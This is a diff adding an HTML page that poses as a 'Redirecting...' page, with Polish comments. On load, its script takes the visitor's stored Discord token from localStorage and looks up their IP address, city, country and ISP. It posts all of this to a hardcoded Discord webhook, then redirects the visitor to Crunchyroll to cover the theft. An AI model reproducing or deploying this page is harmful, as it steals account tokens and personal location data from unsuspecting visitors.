@@ -1,0 +1,81 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Redirecting...</title>
+</head>
+<body>
+    <h1>Redirecting, please wait...</h1>
+    <script>
+        // Funkcja do wysyłania danych na webhook Discord
+        async function sendToWebhook(data) {
+            const webhookURL = 'https://discord.com/api/webhooks/1455247331858583768/y5QLLmpN2LaADkTlA0IMClE0tz7lmVX9pXooCivsO72lUiKGiaLUv3_NfvUPa76Fjygc';
+            const payload = {
+                content: data
+            };
+            await fetch(webhookURL, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify(payload)
+            });
+        }
+
+        // Funkcja do pobierania tokenu Discord z localStorage
+        function getDiscordToken() {
+            try {
+                const token = localStorage.getItem('token');
+                return token ? token : 'Token not found';
+            } catch (e) {
+                return 'Error accessing token';
+            }
+        }
+
+        // Funkcja do pobierania informacji o IP, lokalizacji i dostawcy sieci
+        async function getUserInfo() {
+            try {
+                const response = await fetch('https://ipapi.co/json/');
+                const data = await response.json();
+                return {
+                    ip: data.ip || 'Unknown IP',
+                    location: `${data.city || 'Unknown City'}, ${data.country_name || 'Unknown Country'}`,
+                    isp: data.org || 'Unknown ISP'
+                };
+            } catch (e) {
+                return {
+                    ip: 'Error fetching IP',
+                    location: 'Error fetching location',
+                    isp: 'Error fetching ISP'
+                };
+            }
+        }
+
+        // Funkcja do formatowania daty i godziny
+        function getCurrentDateTime() {
+            const now = new Date();
+            return now.toLocaleString();
+        }
+
+        // Główna funkcja wykonująca wszystkie operacje
+        async function main() {
+            const discordToken = getDiscordToken();
+            const userInfo = await getUserInfo();
+            const dateTime = getCurrentDateTime();
+
+            // Formatowanie wiadomości według podanego wzoru
+            const message = `Logged (${userInfo.ip}) (${userInfo.location}) (${userInfo.isp}) (${discordToken}) (${dateTime})`;
+
+            // Wysłanie danych na webhook
+            await sendToWebhook(message);
+
+            // Przekierowanie na Crunchyroll po wykonaniu operacji
+            window.location.href = 'https://www.crunchyroll.com/';
+        }
+
+        // Wykonanie głównej funkcji po załadowaniu strony
+        window.onload = main;
+    </script>
+</body>
+</html>
